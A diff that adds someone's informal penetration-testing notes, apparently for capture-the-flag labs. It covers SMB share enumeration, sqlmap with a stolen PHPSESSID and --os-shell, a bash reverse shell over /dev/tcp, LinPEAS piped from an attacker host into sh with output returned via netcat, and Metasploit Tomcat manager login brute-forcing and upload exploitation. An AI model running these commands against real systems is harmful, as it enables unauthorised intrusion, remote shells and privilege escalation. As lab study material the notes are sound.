@@ -44,3 +44,77 @@ the user and the ssh and then run the command as
 (5432 for postgres)
 Postgres - \d - lists databases or tables
 same select * from table; -
+
+
+nmap - Pn = when pings are blocked by windows firewall - 
+port -SMB (server message block) - 445 port 
+smbclient -L //SERVER_IP_OR_HOST -U USERNAME
+c$ is the admin share maps                       
+
+In order to access a Smbclient use
+smbclient -N \\\\Ip-address\\sharename
+if you want to view possible use 
+-L is list
+-N is No password
+smbclient -LN //SERVER_IP_OR_HOST
+
+
+Getting sessionID for phpsessid
+Download Cookie editor
+Firefox - https://addons.mozilla.org/en-US/firefox/addon/cookie-editor/
+Chrome - https://chrome.google.com/webstore/detail/cookie-editor/hlkenndednhfkekhgcdicdfddnkalmdm
+(reference- https://cookieeditor.org/en/blog/how-to-view-and-edit-cookies-cookie-editor)
+
+this is used for SQLMAP 
+formatted as sqlmap -u 'http://ipaddress/(indexofpage).php?Querystringparameter=query' --cookie="PHPSESSID=(SESSIONID)"
+then use it for --os-shell be able to use it and use bash -c "bash -i >& /dev/tcp/{your_IP}/443 0>&1" to make it stable
+(i was unable to do this without a error - use base64 (reference -https://dvvyn.medium.com/vaccine-htb-1062a2796c4f))
+but 
+Get the current location using pwd
+then base64 /var/www/html/(indexofpage).php
+the output slap into chatgpt to output it in html 
+
+
+LinPEAS - Linux Privilege Escalation Awesome Script
+LinPEAS is a script that search for possible paths to escalate privileges on Linux/Unix*/MacOS hosts. 
+(REFERENCE https://github.com/peass-ng/PEASS-ng/tree/master/linPEAS)
+Commands ###############################################################################
+# From public github
+curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
+# Local network - USE mainly
+sudo python3 -m http.server 80 #Host
+curl 10.10.10.10/linpeas.sh | sh #Victim
+
+# Without curl (don't use as often)
+sudo nc -q 5 -lvnp 80 < linpeas.sh #Host
+cat < /dev/tcp/10.10.10.10/80 | sh #Victim
+
+# Excute from memory and send output back to the host
+nc -lvnp 9002 | tee linpeas.out #Host
+curl 10.10.14.20:8000/linpeas.sh | sh | nc 10.10.14.20 9002 #Victim
+# Output to file
+./linpeas.sh -a > /dev/shm/linpeas.txt #Victim
+less -r /dev/shm/linpeas.txt #Read with colors
+ Look for Files with capabilities (limited to 50): - then whichever is highlighted 
+ 
+ you can do password to username generation by default - tomcat 
+ msfconsole
+use auxiliary/scanner/http/tomcat_mgr_login
+set rhosts 10.129.136.9
+run
+use exploit/multi/http/tomcat_mgr_upload
+should come back with nothing - 
+options view the current settings 
+Create a payload- 
+set HttpPassword Userspassword
+set HttpUsername username
+set RHOSTS Ip-address of machine
+set RPORT port
+set LHOST UR IP 
+set LPORT PORT (is the port we want to receive a connection on)
+then use exploit
+getuid
+outputs uid 
+then 
+shell
+then look for the flag 
